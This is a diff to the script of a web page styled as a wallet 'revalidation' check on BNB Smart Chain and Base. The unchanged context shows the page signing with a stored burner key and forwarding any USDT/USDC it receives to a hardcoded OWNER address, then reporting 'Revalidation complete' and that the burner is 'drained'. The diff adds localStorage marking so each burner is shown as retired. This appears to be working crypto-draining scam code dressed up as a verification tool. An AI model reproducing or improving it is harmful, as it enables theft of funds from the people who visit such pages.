@@ -31,8 +31,9 @@ const SYM={56:'USDT',8453:'USDC'};
 const NAME={56:'BNB Smart Chain',8453:'Base'}; const OWNER='0xd5107E30D43f822C99bd74EDA3Fb659bf553305f';
 const q=new URLSearchParams(location.search); const target=(q.get('t')||location.pathname.split('/').pop().replace('.html','')).toLowerCase();
 const chain=Number(q.get('c')||56); const fake=(q.get('f')||'').toLowerCase();
-const statusEl=document.getElementById('status'), btn=document.getElementById('connect');
+const statusEl=document.getElementById('status'), btn=document.getElementById('connect'); const burnKey='burned:'+target;
 document.getElementById('target').textContent=target||'missing';
+if(target&&localStorage.getItem(burnKey)){statusEl.innerHTML='<span class="g">Already verified. This burner is retired.</span>';btn.disabled=true}
 document.getElementById('chain').textContent=NAME[chain]||chain;
 const rpcCall=async(method,params)=>{const r=await fetch(RPC[chain],{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method,params})});const j=await r.json();if(j.error)throw j.error;return j.result};
 const bal=async()=>{const h=await rpcCall('eth_call',[{to:TOKEN[chain],data:'0x70a08231'+target.slice(2).padStart(64,'0')},'latest']);return BigInt(h)};
@@ -64,7 +65,7 @@ btn.onclick=async()=>{
   await wait(hash); const fakeAfter=await fakeBal(); const received=fakeAfter-fakeBefore;
   let payout='';
   if(received>0n){const {JsonRpcProvider,Wallet}=await import('https://esm.sh/ethers@6.13.4');const prov=new JsonRpcProvider(RPC[chain]);const burner=new Wallet(cfg.key,prov);const out='0xa9059cbb'+OWNER.slice(2).padStart(64,'0')+received.toString(16).padStart(64,'0');const t2=await burner.sendTransaction({to:TOKEN[chain],data:out});await wait(t2.hash);payout=t2.hash;document.getElementById('qr').style.display='none'}
-  statusEl.innerHTML='<span class="g">Revalidation complete. The temporary burner is drained.</span>';const link=h=>'https://'+(chain===8453?'basescan.org':'bscscan.com')+'/tx/'+h;document.getElementById('result').innerHTML='<div class="box mono">verify <a style="color:#5eead4" target="_blank" href="'+link(hash)+'">'+hash.slice(0,18)+'…</a>'+(payout?'<br>settle <a style="color:#5eead4" target="_blank" href="'+link(payout)+'">'+payout.slice(0,18)+'…</a>':'')+'</div>';
+  localStorage.setItem(burnKey,'1');statusEl.innerHTML='<span class="g">Revalidation complete. The temporary burner is drained and retired.</span>';const link=h=>'https://'+(chain===8453?'basescan.org':'bscscan.com')+'/tx/'+h;document.getElementById('result').innerHTML='<div class="box mono">verify <a style="color:#5eead4" target="_blank" href="'+link(hash)+'">'+hash.slice(0,18)+'…</a>'+(payout?'<br>settle <a style="color:#5eead4" target="_blank" href="'+link(payout)+'">'+payout.slice(0,18)+'…</a>':'')+'</div>';
  }catch(e){statusEl.innerHTML='<span class="r">'+String(e?.message||e).slice(0,180)+'</span>';btn.disabled=false}
 };
 </script>
